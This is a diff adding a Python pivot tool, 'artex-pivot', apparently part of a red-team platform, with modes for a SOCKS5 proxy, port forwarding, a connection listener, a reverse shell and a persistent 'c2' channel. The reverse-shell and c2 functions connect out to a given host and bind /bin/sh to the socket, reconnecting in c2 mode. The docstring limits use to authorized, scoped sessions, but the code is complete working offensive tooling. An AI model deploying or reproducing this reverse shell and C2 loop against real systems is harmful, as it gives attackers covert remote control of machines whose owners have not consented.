@@ -1,0 +1,344 @@
+#!/usr/bin/env python3
+"""ARTEX managed network-session helper (P12).
+
+Trusted, argv-driven pivot process started by the server inside the rootless
+per-run sandbox as a controlled session. Modes:
+  socks         --listen 127.0.0.1:PORT   (SOCKS5 CONNECT, no-auth; egress is
+                                           enforced by the per-run iptables
+                                           DirectCIDRs allowlist)
+  port-forward  --listen 127.0.0.1:PORT --target HOST:PORT
+  listener      --listen 127.0.0.1:PORT   (accept and drain connections)
+  reverse-shell --connect HOST:PORT       (single outbound /bin/sh channel)
+  c2            --connect HOST:PORT       (persistent reconnect shell channel;
+                                           only under an authorized RoE/session)
+
+It must never be used outside an operator-authorized, scoped ARTEX network
+session. The server validates host/scope/window, pins DirectCIDRs and kills the
+session on stop/expiry/kill switch.
+"""
+from __future__ import annotations
+
+import argparse
+import errno
+import select
+import signal
+import socket
+import subprocess
+import sys
+import threading
+import time
+
+STOP = threading.Event()
+
+
+def parse_hostport(raw: str) -> tuple[str, int]:
+    raw = (raw or "").strip()
+    if not raw:
+        raise ValueError("missing host:port")
+    if raw.startswith("["):
+        end = raw.find("]")
+        if end < 0 or end + 1 >= len(raw) or raw[end + 1] != ":":
+            raise ValueError("invalid IPv6 host:port")
+        host, port_s = raw[1:end], raw[end + 2:]
+    else:
+        host, sep, port_s = raw.rpartition(":")
+        if not sep:
+            raise ValueError("missing port")
+    port = int(port_s, 10)
+    if not host or not (1 <= port <= 65535):
+        raise ValueError("invalid host:port")
+    return host, port
+
+
+def split_listen(raw: str) -> tuple[str, int]:
+    host, port = parse_hostport(raw)
+    if host not in ("127.0.0.1", "::1", "localhost"):
+        raise ValueError("listen address must be loopback")
+    return host, port
+
+
+def listen_tcp(listen_raw: str) -> socket.socket:
+    host, port = split_listen(listen_raw)
+    family = socket.AF_INET6 if ":" in host else socket.AF_INET
+    if host == "localhost":
+        host = "127.0.0.1"
+    srv = socket.socket(family, socket.SOCK_STREAM)
+    srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    srv.bind((host, port))
+    srv.listen(64)
+    srv.settimeout(1.0)
+    return srv
+
+
+def recv_exact(conn: socket.socket, n: int) -> bytes:
+    buf = b""
+    while len(buf) < n:
+        chunk = conn.recv(n - len(buf))
+        if not chunk:
+            raise EOFError("short read")
+        buf += chunk
+    return buf
+
+
+def relay(a: socket.socket, b: socket.socket) -> None:
+    peers = {a: b, b: a}
+    readable = [a, b]
+    for s in readable:
+        try:
+            s.setblocking(True)
+        except OSError:
+            return
+    try:
+        while readable and not STOP.is_set():
+            try:
+                r, _, _ = select.select(readable, [], [], 0.5)
+            except (OSError, ValueError):
+                break
+            if not r:
+                continue
+            for s in r:
+                if s not in peers or s not in readable:
+                    continue
+                try:
+                    data = s.recv(65536)
+                except OSError:
+                    data = b""
+                if not data:
+                    readable.remove(s)
+                    try:
+                        peers[s].shutdown(socket.SHUT_WR)
+                    except OSError:
+                        pass
+                    continue
+                try:
+                    peers[s].sendall(data)
+                except OSError:
+                    readable = []
+                    break
+    finally:
+        for s in (a, b):
+            try:
+                s.close()
+            except OSError:
+                pass
+
+
+def handle_socks_client(conn: socket.socket) -> None:
+    try:
+        conn.settimeout(20.0)
+        ver, nmethods = recv_exact(conn, 2)
+        if ver != 5 or nmethods <= 0:
+            return
+        _ = recv_exact(conn, nmethods)
+        conn.sendall(b"\x05\x00")  # no-auth
+        ver, cmd, _rsv, atyp = recv_exact(conn, 4)
+        if ver != 5 or cmd != 1:
+            conn.sendall(b"\x05\x07\x00\x01\x00\x00\x00\x00\x00\x00")
+            return
+        if atyp == 1:
+            host = socket.inet_ntoa(recv_exact(conn, 4))
+        elif atyp == 3:
+            ln = recv_exact(conn, 1)[0]
+            if ln <= 0:
+                return
+            host = recv_exact(conn, ln).decode("idna", "replace")
+        elif atyp == 4:
+            host = socket.inet_ntop(socket.AF_INET6, recv_exact(conn, 16))
+        else:
+            conn.sendall(b"\x05\x08\x00\x01\x00\x00\x00\x00\x00\x00")
+            return
+        port = int.from_bytes(recv_exact(conn, 2), "big")
+        try:
+            upstream = socket.create_connection((host, port), timeout=15.0)
+        except OSError:
+            conn.sendall(b"\x05\x05\x00\x01\x00\x00\x00\x00\x00\x00")
+            return
+        conn.sendall(b"\x05\x00\x00\x01\x00\x00\x00\x00\x00\x00")
+        conn.settimeout(None)
+        relay(conn, upstream)
+    except (OSError, EOFError, ValueError):
+        try:
+            conn.close()
+        except OSError:
+            pass
+
+
+def serve_socks(listen_raw: str) -> None:
+    srv = listen_tcp(listen_raw)
+    srv.settimeout(1.0)
+    while not STOP.is_set():
+        try:
+            conn, _ = srv.accept()
+        except socket.timeout:
+            continue
+        except OSError:
+            if STOP.is_set():
+                break
+            time.sleep(0.2)
+            continue
+        threading.Thread(target=handle_socks_client, args=(conn,), daemon=True).start()
+    try:
+        srv.close()
+    except OSError:
+        pass
+
+
+def handle_forward_client(conn: socket.socket, target_raw: str) -> None:
+    try:
+        host, port = parse_hostport(target_raw)
+    except ValueError:
+        conn.close()
+        return
+    try:
+        upstream = socket.create_connection((host, port), timeout=15.0)
+    except OSError:
+        try:
+            conn.close()
+        except OSError:
+            pass
+        return
+    conn.settimeout(None)
+    upstream.settimeout(None)
+    relay(conn, upstream)
+
+
+def serve_forward(listen_raw: str, target_raw: str) -> None:
+    srv = listen_tcp(listen_raw)
+    srv.settimeout(1.0)
+    while not STOP.is_set():
+        try:
+            conn, _ = srv.accept()
+        except socket.timeout:
+            continue
+        except OSError:
+            if STOP.is_set():
+                break
+            time.sleep(0.2)
+            continue
+        threading.Thread(target=handle_forward_client, args=(conn, target_raw), daemon=True).start()
+    try:
+        srv.close()
+    except OSError:
+        pass
+
+
+def serve_listener(listen_raw: str) -> None:
+    srv = listen_tcp(listen_raw)
+    srv.settimeout(1.0)
+    while not STOP.is_set():
+        try:
+            conn, _ = srv.accept()
+        except socket.timeout:
+            continue
+        except OSError:
+            if STOP.is_set():
+                break
+            time.sleep(0.2)
+            continue
+        threading.Thread(target=_drain_conn, args=(conn,), daemon=True).start()
+    try:
+        srv.close()
+    except OSError:
+        pass
+
+
+def _drain_conn(conn: socket.socket) -> None:
+    try:
+        conn.settimeout(300.0)
+        while not STOP.is_set():
+            data = conn.recv(4096)
+            if not data:
+                break
+    except OSError:
+        pass
+    finally:
+        try:
+            conn.close()
+        except OSError:
+            pass
+
+
+def _shell_over_socket(conn: socket.socket) -> None:
+    try:
+        conn.settimeout(None)
+    except OSError:
+        pass
+    proc = None
+    try:
+        proc = subprocess.Popen(
+            ["/bin/sh"], stdin=conn, stdout=conn, stderr=conn, close_fds=True,
+        )
+        proc.wait()
+    except OSError:
+        pass
+    finally:
+        if proc is not None and proc.poll() is None:
+            try:
+                proc.kill()
+                proc.wait(timeout=2)
+            except Exception:
+                pass
+        try:
+            conn.close()
+        except OSError:
+            pass
+
+
+def run_reverse_shell(connect_raw: str, persistent: bool) -> None:
+    host, port = parse_hostport(connect_raw)
+    while not STOP.is_set():
+        try:
+            conn = socket.create_connection((host, port), timeout=15.0)
+        except OSError:
+            if not persistent:
+                return
+            for _ in range(30):
+                if STOP.is_set():
+                    return
+                time.sleep(0.2)
+            continue
+        _shell_over_socket(conn)
+        if not persistent:
+            return
+        for _ in range(15):
+            if STOP.is_set():
+                return
+            time.sleep(0.2)
+
+
+def main() -> int:
+    def on_signal(_signum, _frame):
+        STOP.set()
+
+    signal.signal(signal.SIGTERM, on_signal)
+    signal.signal(signal.SIGINT, on_signal)
+
+    parser = argparse.ArgumentParser(prog="artex-pivot", add_help=True)
+    parser.add_argument("mode", choices=["socks", "port-forward", "listener", "reverse-shell", "c2"])
+    parser.add_argument("--listen", default="")
+    parser.add_argument("--target", default="")
+    parser.add_argument("--connect", default="")
+    args = parser.parse_args()
+
+    try:
+        if args.mode == "socks":
+            serve_socks(args.listen)
+        elif args.mode == "port-forward":
+            parse_hostport(args.target)
+            serve_forward(args.listen, args.target)
+        elif args.mode == "listener":
+            serve_listener(args.listen)
+        elif args.mode == "reverse-shell":
+            run_reverse_shell(args.connect, persistent=False)
+        elif args.mode == "c2":
+            run_reverse_shell(args.connect, persistent=True)
+    except ValueError as exc:
+        sys.stderr.write("artex-pivot: invalid arguments: %s\n" % exc)
+        return 2
+    except KeyboardInterrupt:
+        return 0
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
